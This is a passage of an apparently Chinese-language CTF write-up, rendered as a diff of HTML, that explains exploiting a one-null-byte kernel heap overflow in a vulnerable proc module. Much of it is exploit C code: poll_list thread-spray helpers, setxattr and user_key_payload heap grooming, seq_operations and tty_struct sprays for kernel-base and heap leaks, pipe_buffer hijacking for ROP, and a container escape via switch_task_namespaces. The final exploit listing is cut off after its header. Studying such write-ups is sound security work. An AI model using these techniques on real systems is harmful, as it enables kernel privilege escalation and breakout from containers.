+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;....
+}</code></pre>
+<p>在我们将所有传入的 <code>poll_list</code>复制到内核空间之后，调用 <code>do_poll()</code>函数来监视我们提供的文件描述符，直到发生特定事件或者计时器到期，这里的 <code>end_time</code>就是我们 <code>poll</code>系统调用 所传入的第三个参数，也就是说只要我们愿意，该 <code>poll_list</code>内存块可以在内核中长期存在。</p>
+<p>在 <code>do_poll()</code>函数调用完毕后，他将会接着调用 <code>poll_freewait()</code>函数来进行阻塞，直到发生事件或者计时器到期，在此之后会进行状态的写入，然后在 while 循环中释放我们的 <code>poll_list</code>，而这里如果 <code>walk-&gt;next</code>不为空的化，那么该kfree将会持续，所以<strong>我们这里要么是合法object，要么是NULL</strong></p>
+<p>由于调用 <code>poll</code>系统调用会阻塞自身，因此我们尝试使用线程来帮助我们完成这一工作 :)</p>
+<p>这里可以写一个通用的模板来方便我们使用</p>
+<pre><code>#include &lt;poll.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;stdio.h&gt;
+#include &lt;pthread.h&gt;
+
+#define N_STACK_PPS 240
+#define POLL_LIST_SIZE 16
+#define POLLFD_SIZE 8;
+#define PAGE_SIZE 4096
+
+pthread_mutex_t mutex = PTHREAD_MUTEX_INITIALIZER;
+int poll_tid[0x1000];
+int fds[0x100];&nbsp;&nbsp;//monitor target fd
+int poll_threads;
+
+struct poll_args{
+&nbsp; &nbsp; int t_id;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//thread_id
+&nbsp; &nbsp; int size;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//the size you want to allocated
+&nbsp; &nbsp; int timeout;
+};
+
+void alloc_poll_list(void *args){
+&nbsp; &nbsp; struct pollfd *pfds;
+&nbsp; &nbsp; int id, want_size, timeout, nfds;
+&nbsp; &nbsp; id = ((struct poll_args *)args)-&gt;t_id;
+&nbsp; &nbsp; want_size = ((struct poll_args *)args)-&gt;size;
+&nbsp; &nbsp; timeout = ((struct poll_args *)args)-&gt;timeout;
+
+&nbsp; &nbsp; /* nfds need modify :) */
+&nbsp; &nbsp; want_size = want_size - ((want_size/PAGE_SIZE)+1)*POLL_LIST_SIZE;
+&nbsp; &nbsp; nfds = (N_STACK_PPS + want_size)/POLLFD_SIZE;
+
+&nbsp; &nbsp; pfds = calloc(nfds, sizeof(struct pollfd));
+&nbsp; &nbsp; for(int i = 0; i &lt; nfds; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pfds[0].fd = fds[0];
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pfds[0].events = POLLERR;
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; pthread_mutex_lock(&mutex);
+&nbsp; &nbsp; poll_threads++;
+&nbsp; &nbsp; pthread_mutex_unlock(&mutex);
+
+&nbsp; &nbsp; poll(pfds, nfds, timeout);
+
+}
+
+void create_poll_thread(int id, size_t size, int timeout){
+&nbsp; &nbsp; if(id &lt; 0 || size &lt; 0 || timeout &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x]create_poll_thread: Wrong argument!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);
+&nbsp; &nbsp; }
+
+&nbsp; &nbsp; /* Include the poll_list head */
+&nbsp; &nbsp; if(!(size%PAGE_SIZE == 0 || size%PAGE_SIZE &lt; 0x10)){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;printf("[x]create_poll_thread: size you want have to be suitable!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit(1);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; struct poll_args *args;
+&nbsp; &nbsp; args = calloc(1, sizeof(struct poll_args));
+&nbsp; &nbsp; args-&gt;t_id = id;
+&nbsp; &nbsp; args-&gt;size = size;
+&nbsp; &nbsp; args-&gt;timeout = timeout;
+&nbsp; &nbsp; pthread_create((void *)&poll_tid[id], 0, (void *)alloc_poll_list, (void *)args); 
+}
+
+void join_poll_threads(){
+&nbsp; &nbsp; for(int i = 0; i &lt; poll_threads; i++ ){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pthread_join(poll_tid[i], NULL);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; poll_threads = 0;
+}
+
+[...]
+
+&nbsp; &nbsp; fds[0] = open("/etc/passwd", O_RDONLY);
+&nbsp; &nbsp; create_poll_thread(0, 4096 + 4096 + 32, 3000);
+&nbsp; &nbsp; join_poll_threads();
+
+[...]
+</code></pre>
+<h2 id="48365861_0x03-漏洞利用">0x03 漏洞利用</h2>
+<h3 id="48365861_大致思路">大致思路</h3>
+<p>仅仅一个NULL字节的溢出能够给我带来什么呢，我们想到最容易利用的就是指针了，如果说我们零字节可以覆盖一个结构体的第一个字节，并且该结构体的第一个字段为一个指针的化，那么我们就完成了一个指针的重定向，但是我们怎么能保证 <code>0xdeadbeef</code>和 <code>0xdeadbe00</code>都是合法指针且能为我们所用呢？</p>
+<p>不必惊慌，堆喷会为我们解决这一切。</p>
+<p>我们都知道，分配出来的slab都是以一个page为单位的，并且我们可以找到许多结构体，他们的大小可以被0x100所整除，例如 <code>seq_operation</code>、 它的地址末一字节只有可能有以下几种情况 <code>0x00、0x20、0x40、0x60、0x80、0xa0、0xc0、0xe0</code>,因此如果说我们可以堆喷这样的一类结构体，然后将其中某个结构体的低一子节覆盖为 <code>\x00</code>，那么就会造成两个指针指向同一块地址的情况</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/562c11dfa9ec8a132ffdfad4b103918fa0ecc01b.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>知道了这个利用技巧，那么我们就来构造环境。</p>
+<p>我们第一步首先是要选则恰当的结构体，上面举出的简单例子是0x20大小的结构体，恰好可以作为我们的目标，但是这还不够，还记得上面说到的在释放 <code>poll_list</code>的过程当中，如果 <code>walk-&gt;next</code>指针不为空，则会一直释放下去的事情吗，因此如果说我们的该结构体首8字节不为 <code>NULL</code>的化，那么很有可能在释放 <code>poll_list</code>的过程当中访问到非法地址导致panic，因此这里我们选择一个弹性大小的 <code>user_key_payload</code>结构体，他的首字段 <code>user_key_payload.rcu</code>在分配初期并不会进行初始化，很适合我们使用。</p>
+<p>但虽说不会初始化，但难保其中不存有原先便存在的值，所以在堆喷 <code>user_key_payload</code>之前我们需要先用0将object的内容进行覆盖，出题者所给出的解决方案就是在 <code>add_key</code>之前使用 <code>setxattr</code>系统调用来首先分配出一个object然后覆盖其中的值为0，然后由于setxattr系统调用的特性，在结束后会自动将刚才申请的堆块进行释放，然后使得该堆块被分配为&nbsp;&nbsp;<code>user_key_payload</code></p>
+<h3 id="48365861_具体过程">具体过程</h3>
+<h4 id="48365861_1.前期准备">1.前期准备</h4>
+<p>首先我们需要利用程序当中模块的漏洞，由于在上面的大致思路已经讲解，我们首先堆喷 <code>seq_operations</code>结构体，将我们 kmalloc-32的slab进行清洗，清洗完成后就可以开始堆喷我们的 <code>victim struct</code>，也就是 <code>user_key_payload</code>，此时现存的slab大致如下：</p>
+<pre><code class="language-c">&nbsp; &nbsp; for(int i = 0; i &lt; SEQ_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_id[i] = alloc_seq_op();
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(seq_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Allocate the seq_operations failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }</code></pre>
+<p>这里我可以确定其开启了 <code>CONFIG_FREELIST_RANDOM</code>和 <code>CONFIG_FREELIST_HARDENED</code>两个配置，具体可以在调试过程当中发现</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/ac6eddc451da81cb9d4559f91466d01609243167.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>上面图片截自部分kmalloc-32slab，我们可以看到其中的object有一部分是包含了四个内核地址，这个就是 <code>seq_operations</code>，其他的就是空闲的object，我们可以发现空闲object的next指针是位于0x10偏移处，并且是个很奇怪的值，因此推断肯定是开启了随机值异或的配置:)</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/71cf3bc79f3df8dc5c7655a58b11728b471028bf.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>因此这样更方便我们之后堆喷user_key_payload，当然在堆喷期间我们需要开启线程堆喷我们的 <code>poll_list</code>，这里需要堆喷的大小为 <code>4096+32</code>,这里注意我们使用到了 <code>setxattr</code>来首先将前8字节清空，具体原因在上面已经讲解， 如下：</p>
+<pre><code class="language-c">&nbsp;&nbsp;for(int i = 0; i &lt; 72; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; } 
+
+&nbsp; &nbsp; info_log("Step IV: Spraying the poll_list in type 4096+32...");
+&nbsp; &nbsp; bind_core(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 14; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;create_poll_thread(i, 4096+32, 3000, 0);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; bind_core(0);
+&nbsp; &nbsp; while(poll_threads != 14){};
+
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; info_log("Step V: Spraying remain of the 0x20 user_key_payload...");
+&nbsp; &nbsp; for(int i = 72; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }&nbsp;&nbsp;
+</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/f7246b600c338744fe4ef548170fd9f9d72aa07f.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<h4 id="48365861_2.漏洞利用">2.漏洞利用</h4>
+<p>构造成上述环境后我们就可以利用我们的漏洞模块，设置size为4096就可以造成一个零字节溢出，如下：</p>
+<pre><code class="language-c">&nbsp; &nbsp; info_log("Step VI: Insert the proc_rw/cormons's 4096 object and free random one user_key_payload..");
+&nbsp; &nbsp; write(proc_fd, data, 4096); 
+&nbsp; &nbsp; join_poll_threads();
+</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/e61190ef76c6a7ef99c97212bbfaaf51f3de6613.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>我们也可以通过调试来看看，首先可以查看一下漏洞模块分配到的kmalloc-4k的块</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/8d5494eef01f3a294c110ffadf25bc315c607c2d.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>其中rax就是我们分配到的4k块，此时仅仅是才分配还没有进行溢出操作，因此我们又接着看了它相邻的4k块，好的，接下来我们执行完 <code>cormon_proc_write</code>函数，查看溢出后的效果</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/8d5494eef01f3a294c190ffadf25bc315c607c35.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>可以看到确实将相邻 <code>poll_list-&gt;next</code>指针的低一字节覆盖为0，然后我们查看其中目标发现确实是我们的序号为0x8e的 <code>user_key_payload</code></p>
+<p>什么?你说如果碰巧指向了 <code>seq_operations</code>或者 其他的<code>poll_list</code>是不是很难办.</p>
+<p>难办?难办那就别办咯!（掀桌）</p>
+<p>
+<ignore_js_op>
+
+<img aid="2663434" src="https://static.52pojie.cn/static/image/common/none.gif" zoomfile="https://attach.52pojie.cn/forum/202312/12/172316h6esaq0giar8uep0.jpg" file="https://attach.52pojie.cn/forum/202312/12/172316h6esaq0giar8uep0.jpg" class="zoom" onclick="zoom(this, this.src, 0, 0, 0)" width="474" id="aimg_2663434" inpost="1" />
+
+<div class="tip tip_4 aimg_tip" id="aimg_2663434_menu" style="position: absolute; display: none" disautofocus="true">
+<div class="xs0">
+<p><strong>OIP.jpg</strong> <em class="xg1">(35.71 KB, 下载次数: 1)</em></p>
+<p>
+<a href="forum.php?mod=attachment&amp;aid=MjY2MzQzNHxlNzZlMzAxNnwxNzk3NzkyNTI2fDIxMDAwNDZ8MTg0OTE4OQ%3D%3D&amp;nothumb=yes" target="_blank">下载附件</a>
+
+</p>
+
+<p class="xg1 y">2023-12-12 17:23 上传</p>
+
+</div>
+<div class="tip_horn"></div>
+</div>
+
+</ignore_js_op>
+</p>
+<p>实际上我们堆喷的大部分仍然是user_key_payload，因此出现这种情况并不是很多，若出现了那只能说是一边承认自己脸黑一边重开了(</p>
+<h4 id="48365861_3.地址泄露">3.地址泄露</h4>
+<p>好的接下来我们获得了内核当中两个指针分别都指向一个 <code>user_key_payload</code>,此时我们只需要等带 <code>poll_list</code>超时自动释放链条上的所有堆块，这里肯定会将该 <code>victim user_key_payload</code>释放，这样就构造出来UAF供我们使用，此时我们再堆喷 <code>seq_operations</code>来获取它</p>
+<pre><code class="language-c">&nbsp; &nbsp; info_log("Step VII: Construct UAF by seq_operations...");
+&nbsp; &nbsp; for(int i = SEQ_SPRAY_NR; i &lt; SEQ_SPRAY_NR + 128; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;seq_id[i] = alloc_seq_op();
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(seq_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Allocate the seq_operations failed");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/8d5494eef01f3a294ded10fadf25bc315c607cd9.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>红色堆块是我们堆喷之后 <code>user_key_payload</code>和 <code>seq_operations</code>同时指向的堆块，此时我们依次读取所有的 <code>user_key_payload</code>，如果读取内容大于最开始分配的8字节则说明找到了该victim，这里又知道 <code>seq_operations</code>结构体偏移0x18处初始化应该为 <code>proc_single_show</code>，他是一个内核全局函数，因此我们可以借此泄露出内核的基地址:)</p>
+<p>但是光泄露出基地址还远远不够，我们仍需要内核堆上的地址才能进行完整的利用,要泄露堆地址我们可以通过 <code>tty_struct</code>结构体来进行，这里存在一个技巧，那就是创建 <code>struct tty_struct</code>的时候会额外创建一个32字节大小的结构体 <code>tty_file_private</code></p>
+<pre><code>struct tty_file_private {
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct tty_struct *tty;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct file *file;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;struct list_head list;
+};</code></pre>
+<p>其中第一个字段指向与自身绑定的tty_struct，因此我们可以利用这一点来进行溢出</p>
+<p>此时我们释放除了 <code>victim user_key_payload</code>以外的所有 <code>user_key_payload</code>,然后堆喷 <code>struct tty_struct</code> 这样就会变成以下情况</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/314e251f95cad1c825e73813393e6709c93d51a2.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>这样我们再次读取 <code>victim user_key_payload</code>就会造成堆地址泄露，且这个堆地址是某个 <code>tty_struct</code></p>
+<pre><code class="language-c">for(int i = 0; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(i == victim_key_idx) continue;
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_revoke(key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_unlink(key_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; TTY_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ptmx_id[i] = open("/dev/ptmx", O_RDWR | O_NOCTTY);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(ptmx_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("Alloc the ptmx failed...");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; }
+&nbsp; &nbsp; if(key_read(key_id[victim_key_idx], data, 0x1000) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("read victim key failed");
+&nbsp; &nbsp; }&nbsp; &nbsp; 
+&nbsp; &nbsp; if(leak_heap_addr(data) &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;error_log("leak heap base failed");
+&nbsp; &nbsp; }
+</code></pre>
+<h4 id="48365861_4.劫持执行流">4.劫持执行流</h4>
+<p>我们本次选择 <code>pipe_buffer</code>来作为我们的目标，我们现在手上还存在着的一个 <code>victim user_key_payload</code>.这里我们释放所有的 <code>seq_operations</code>，其中也释放掉了 <code>victim user_key_payload</code>，这样以来就又制造出来一个UAF漏洞，然后再堆喷 32字节大小的 <code>poll_list</code>，就会造成以下结果</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/9f2f070828381f300af8499def014c086e06f026.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>这里注意仍会有一个 <code>poll_list</code>也指向我们的 <code>victim user_key_payload</code></p>
+<pre><code class="language-c">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;info_log("Step IX: Hijack the control stream...");
+&nbsp; &nbsp; puts("Free the part2 seq_operations...");
+&nbsp; &nbsp; for(int i = SEQ_SPRAY_NR; i &lt; SEQ_SPRAY_NR + 128; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(seq_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; puts("Allocate 32 size poll_list...");
+&nbsp; &nbsp; /* these up will free twice the victim user_key_payload */
+&nbsp; &nbsp; bind_core(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 192; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;create_poll_thread(i, 32, 4000, 1);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; bind_core(0);
+&nbsp; &nbsp; while(poll_threads != 192){};
+&nbsp; &nbsp; sleep(1);
+</code></pre>
+<p>然后我们在这里释放掉我们的 <code>victim user_key_payload</code>，这样就会造成一个 <code>poll_list</code>存在UAF，然后我们此时的目的是修改这个 <code>poll_list</code>的next指针，使得时钟到的时候能够自动释放该指针指向的堆块，这里我们将其中的next指针修改为我们之前泄露的某个 <code>tty_struct</code>的地址-0x18，这里减去0x18是为了不让我们之后分配到的 <code>user_key_payload</code>头部的0x18字节影响到，如下：</p>
+<pre><code class="language-c">puts("Free victim user_key_payload to construct poll_list uaf...");
+&nbsp; &nbsp; key_revoke(key_id[victim_key_idx]);
+&nbsp; &nbsp; key_unlink(key_id[victim_key_idx]);
+&nbsp; &nbsp; ((size_t *)data)[0] = page_offset_base - 0x18;
+&nbsp; &nbsp; sleep(1); 
+&nbsp; &nbsp; puts("Allocate setxattr and user_key_payload...");
+&nbsp; &nbsp; for(int i = 0; i &lt; USER_KEY_PAYLOAD_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;setxattr("/home/user/.bashrc", "user.x", data, 32, XATTR_CREATE);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sprintf(description, "payload_%d", i);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;memset(buff, i, sizeof(buff));
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;key_id[i] = key_alloc(description, buff, 0x8);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(key_id[i] &lt; 0){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;printf("[X]key index %d id is %d\n", i,key_id[i]);
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;error_log("key alloc failed!");
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}
+&nbsp; &nbsp; } 
+</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/908fa0ec08fa513ddc69a8ea7b6d55fbb3fbd9c0.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>可以看到其中浅灰色的部分就是我们想要达到的效果，这里想要达成修改同之前清洗一样，使用 <code>setxattr</code>的手段对每个分配到的kmalloc-32进行清洗，此时就是变成写 <code>target-0x18</code>，为了避免之后这里的值被修改，因此紧接着再次分配 32字节大小的 <code>user_key_payload</code>进行占位，情况如下：</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/8d5494eef01f3a2973fb12fadf25bc315c607cd7.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>截至目前，红色快部分的 <code>poll_list</code>的头八字节已经被成功固定为 <code>target-0x18</code></p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/728da9773912b31b61420a1dc018367adab4e1dd.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>此时我们立刻释放所有的 <code>tty_struct</code>，然后堆喷0x400大小的 <code>pipe_buffer</code>，构造如下效果：</p>
+<pre><code class="language-c"> puts("Free all the tty and alloc pipe_buffer...");
+&nbsp; &nbsp; for(int i = 0; i &lt; TTY_SPRAY_NR; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;close(ptmx_id[i]);
+&nbsp; &nbsp; }
+&nbsp; &nbsp; sleep(1);
+&nbsp; &nbsp; for(int i = 0; i &lt; 0x400; i++){
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;alloc_pipe_buffer(i);
+&nbsp; &nbsp; }
+</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/aec379310a55b31928fa454105a98226cffc1787.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>然后我们等待 <code>poll_list</code>计时器到达然后进行释放，这里就会释放掉我们 <code>target-0x18</code>开头的虚假 1k object，然后我们此时堆喷1k大小的 user_key_payload就可以写入pipe_buffer了，此时我们可以修改他的ops函数数组来进行ROP</p>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/a2cc7cd98d1001e97a47d33bfe0e7bec54e7978f.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>这样最后找到合适的gadget即可进行提权</p>
+<h4 id="48365861_5.容器逃逸">5.容器逃逸</h4>
+<p>这里虽然说我们已经可以进行提权，但是还完全不够，因为提升的权限仅仅是我们docker容器的root权限，并不是我们真正的root，因此这里需要我们进行下一步操作</p>
+<p>我们在容器中可以通过内核函数 <code>find_task_by_vpid</code>来寻找task_struct，这里我们可以首先在容器内部完成提权，然后使用函数 <code>find_task_by_vpid(1)</code>来获得<strong>容器中的init/swap进程的 <code>task_struct</code></strong>，</p>
+<p>容器中的逃逸并不像vm那样存在<code>hypervisor</code>，这里我们只需要进行命名空间的切换即可，而常用的切换命名空间的系统调用例如 <code>unshare、setns</code>都被seccomp禁用，因此我们利用一个替换者那就是 <code>switch_task_namespaces()</code></p>
+<p>我们将当前命名空间下的init进程的命名空间切换为<strong>内核当中的 <code>init_proxy</code></strong>，<strong>这里是由内核当中提取的，并不是docker当中的 <code>init_proxy</code></strong>，总结下来就是调用下面的函数</p>
+<pre><code>switch_task_namespaces(task, init_proxy);</code></pre>
+<p>但是上面的部分还不足成功逃逸，</p>
+<p>由于setns被过滤，这导致我们无法在返回用户空间后进入其他的命名空间，因此我们需要模拟 setns()函数中的 <code>commit_nsset()</code>功能，我们利用函数 <code>copy_fs_struct</code> 获取内核当中的 <code>init_fs</code>所对应的 <code>fs_struct</code>结构体，然后赋值给我们当前进程的 <code>task_struct-&gt;fs</code>，这样就实现了资源的转移，也就是说调用下面的函数</p>
+<pre><code>find_task_by_vpid(getpid())-&gt;fs = copy_fs_struct(init_fs);</code></pre>
+<p><img src="http://imgsrc.baidu.com/forum/pic/item/b999a9014c086e06f814fe7f44087bf40ad1cb43.jpg" alt="" target="_blank" rel="noopener noreferrer nofollow" /></p>
+<p>最终exp如下：</p>
+<pre><code class="language-c">#define _GNU_SOURCE
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;fcntl.h&gt;
+#include &lt;sys/ioctl.h&gt;
+#include &lt;unistd.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 
+#include &lt;fcntl.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 
+#include &lt;signal.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;
+#include &lt;poll.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;
+#include &lt;string.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;
+#include &lt;sys/mman.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 
+#include &lt;syscall.h&gt;&nbsp; &nbsp;&nbsp; &nbsp; 
+#include &lt;poll.h&gt;&nbsp; &nbsp;&nbsp; &nbsp;
+#include &lt;sys/types.h&gt;
+#include &lt;linux/userfaultfd.h&gt;
+#include &lt;pthread.h&gt;
+#include &lt;errno.h&gt;
+#include &lt;sys/sem.h&gt;
+#include &lt;semaphore.h&gt;
+#include &lt;sched.h&gt;
+#include &lt;linux/keyctl.h&gt;
+#include &lt;sys/xattr.h&gt;
+#include &lt;sys/stat.h&gt;
+
+#define USER_KEY_PAYLOAD_SPRAY_NR 199
+#define SEQ_SPRAY_NR 256
+#define TTY_SPRAY_NR 72
+#define KEY_SPEC_PROCESS_KEYRING&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;-2&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* - key ID for process-specific keyring */
+
+/* keyctl commands */
+#define KEYCTL_UPDATE&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;2&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* update a key */
+#define KEYCTL_REVOKE&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* revoke a key */
+#define KEYCTL_UNLINK&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;9&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* unlink a key from a keyring */
+#define KEYCTL_READ&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;11&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;/* read a key or keyring's contents */
+#define KERNEL_MASK 0xffffffff00000000
+#define HEAP_MASK 0xffff000000000000
